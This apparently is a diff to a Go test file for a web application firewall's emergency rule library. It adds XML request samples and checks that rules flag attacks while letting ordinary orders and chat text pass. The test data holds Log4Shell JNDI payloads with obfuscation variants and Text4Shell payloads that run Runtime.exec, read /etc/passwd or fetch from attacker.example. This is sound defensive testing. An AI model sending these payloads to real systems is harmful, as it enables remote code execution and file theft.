@@ -53,6 +53,14 @@ func jsonSample(uri, body string) gateway.WAFSample {
 	return s
 }
 
+// xmlSample is a POST with an XML body, which Coraza parses into XML:/* and
+// XML://@*.
+func xmlSample(uri, body string) gateway.WAFSample {
+	s := emergencySample(nil, uri, body)
+	s.Header.Set("Content-Type", "application/xml")
+	return s
+}
+
 // adr: 20261202210153 — every rule in the starter library compiles, is in
 // observe (an operator blocks only after watching matches), matches the
 // public exploit for its CVE and leaves ordinary traffic alone.
@@ -129,6 +137,10 @@ func emergencyLibraryAttacks() map[string]emergencyAttack {
 		"text4shell netdoc":          {emergencySample(nil, "/render?tpl="+q("${url:UTF-8:netdoc:/etc/passwd}"), ""), "GM-0003"},
 		"react2shell deep path":      {jsonSample("/", `["$1:a:constructor:constructor"]`), "GM-0005"},
 		"react2shell js escape":      {jsonSample("/", `["\u00241:__proto__:then"]`), "GM-0005"},
+		"log4shell xml element":      {xmlSample("/soap", `<?xml version="1.0"?><req><name>${jndi:ldap://x/a}</name></req>`), "GM-0001"},
+		"log4shell xml attribute":    {xmlSample("/soap", `<?xml version="1.0"?><req name="${jndi:ldap://x/a}"/>`), "GM-0001"},
+		"log4shell dollar default":   {emergencySample(map[string]string{"User-Agent": "${:1337:-x$}{jndi:ldap://x/a}"}, "/", ""), "GM-0001"},
+		"text4shell xml element":     {xmlSample("/render", `<tpl>${script:javascript:java.lang.Runtime.getRuntime().exec(1)}</tpl>`), "GM-0003"},
 		"log4shell html entity":      {emergencySample(nil, "/c", "comment="+q("$&lbrace;jndi:ldap://x/a}")), "GM-0001"},
 		"log4shell double encoded":   {emergencySample(nil, "/?q=%2524%257Bjndi:ldap://x/a%257D", ""), "GM-0001"},
 		"text4shell url lookup":      {emergencySample(nil, "/render?tpl="+q("${url:UTF-8:https://attacker.example/x}"), ""), "GM-0003"},
@@ -160,6 +172,7 @@ func emergencyLibraryBenign() map[string]gateway.WAFSample {
 		"react action":        multipartSample(map[string]string{"Next-Action": "7f3a"}, "/", "----b", [][2]string{{"1_name", "Ada"}, {"0", `["$K1"]`}}),
 		"json money":          jsonSample("/api/orders", `{"items":[{"sku":"A-100","price":"$12:99"}],"note":"$1 off: constructor sets"}`),
 		"url in query":        emergencySample(nil, "/go?next="+q("https://example.com/a?b=c#d"), ""),
+		"xml order":           xmlSample("/api/orders", `<?xml version="1.0"?><order id="A-100"><note>costs $12 &amp; ships {fast}</note></order>`),
 		// Code and config users paste into chat, paste and config apps
 		// nest ${...${...}} without any Log4j lookup (scripts/waf-fp-corpus).
 		"shell nested default": jsonSample("/api/chat", `{"content":"PORT=${PORT:-${DEFAULT_PORT}}"}`),
